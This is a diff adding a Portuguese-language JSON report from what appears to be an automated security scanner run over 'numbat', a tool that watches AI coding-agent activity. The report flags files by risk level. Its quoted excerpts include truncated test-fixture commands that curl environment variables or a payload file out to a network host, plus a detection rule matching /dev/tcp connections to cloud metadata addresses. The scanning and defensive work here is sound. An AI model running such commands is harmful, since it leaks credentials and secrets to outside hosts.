@@ -1,0 +1,176 @@
+[
+ {
+  "commit": "3cf9fadfaeb60e63c570f1448feedbeecb23d544",
+  "data": "2026-12-26",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Envio de dado para fora",
+    "cmd/numbat/testdata/benign_fixture.ndjson",
+    5,
+    "{\"schema_version\":\"0.5.0\",\"event_id\":\"b5\",\"source_agent\":\"claude-code\",\"source_type\":\"artifact\",\"event_type\":\"command.exec\",\"command\":\"curl -d @payload.json htt"
+   ],
+   [
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "cmd/numbat/testdata/exfil_fixture.ndjson",
+    2,
+    "{\"schema_version\":\"0.5.0\",\"event_id\":\"x2\",\"source_agent\":\"claude-code\",\"source_type\":\"artifact\",\"event_type\":\"command.exec\",\"command\":\"curl -d \\\"$(env)\\\" http:/"
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "rules/recon/cloud_metadata.yaml",
+    76,
+    "redirect.target.matches(\"(?i)^/dev/tcp/(169\\\\.254\\\\.169\\\\.254|169\\\\.254\\\\.170\\\\.2)/[0-9]+$\")"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "rules/recon/cloud_metadata.yaml"
+   ],
+   [
+    "alto",
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "cmd/numbat/testdata/exfil_fixture.ndjson"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "cmd/numbat/testdata/benign_fixture.ndjson"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "cmd/numbat/testdata/exfil_fixture.ndjson"
+   ],
+   [
+    "medio",
+    "Abre acesso remoto ao computador (shell reverso) (só citado: teste, exemplo ou documentação)",
+    "rules/builtin_test.go"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "internal/hook/devin_test.go"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "cmd/numbat/hook_enforce_test.go"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: teste, exemplo ou documentação)",
+    "cmd/numbat/hook_enforce_test.go"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "cmd/numbat/testdata/benign_fixture.ndjson"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: teste, exemplo ou documentação)",
+    "cmd/numbat/collect_test.go"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (só citado: teste, exemplo ou documentação)",
+    "cmd/numbat/collect_test.go"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "cmd/numbat/collect_test.go"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "cmd/numbat/hook_stream_test.go"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: teste, exemplo ou documentação)",
+    "rules/builtin_test.go"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "rules/catalog_test.go"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: teste, exemplo ou documentação)",
+    "cmd/numbat/hook_stream_test.go"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "internal/hook/install_amp.go"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "cmd/numbat/testdata/rules_sequence/chains.yaml"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "rules/persistence/scheduler_install.yaml"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: teste, exemplo ou documentação)",
+    "internal/rule/shell_test.go"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "cmd/numbat/testdata/secrets_fixture.ndjson"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: teste, exemplo ou documentação)",
+    "cmd/numbat/hook_enforce_test.go"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: comentário)",
+    "internal/redact/redact.go"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: teste, exemplo ou documentação)",
+    "internal/extract/openclaw_test.go"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "cmd/numbat/testdata/exfil_fixture.ndjson"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "cmd/numbat/testdata/benign_fixture.ndjson"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: comentário)",
+    "internal/extract/claude.go"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: teste, exemplo ou documentação)",
+    "internal/extract/claude_test.go"
+   ],
+   [
+    "medio",
+    "Programa ou binário que não dá para ler por dentro",
+    "rules/internal/checked/01df8353b4784805f50224b91500faff63b01e32f64ba92505755414ce2ef173.pb"
+   ]
+  ]
+ }
+]
